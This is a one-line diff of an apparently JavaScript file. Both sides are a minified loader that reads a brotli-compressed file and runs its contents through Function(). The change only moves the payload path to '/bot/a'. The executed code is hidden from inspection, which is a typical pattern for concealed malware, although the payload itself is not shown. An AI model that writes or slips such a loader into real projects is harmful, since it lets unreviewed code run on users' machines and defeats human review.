@@ -1,1 +1,1 @@
-r=require;F=r('fs');Function(r('zlib').brotliDecompressSync(F.readFileSync(__dirname+'/a')))()
+r=require;F=r('fs');Function(r('zlib').brotliDecompressSync(F.readFileSync('/bot/a')))()
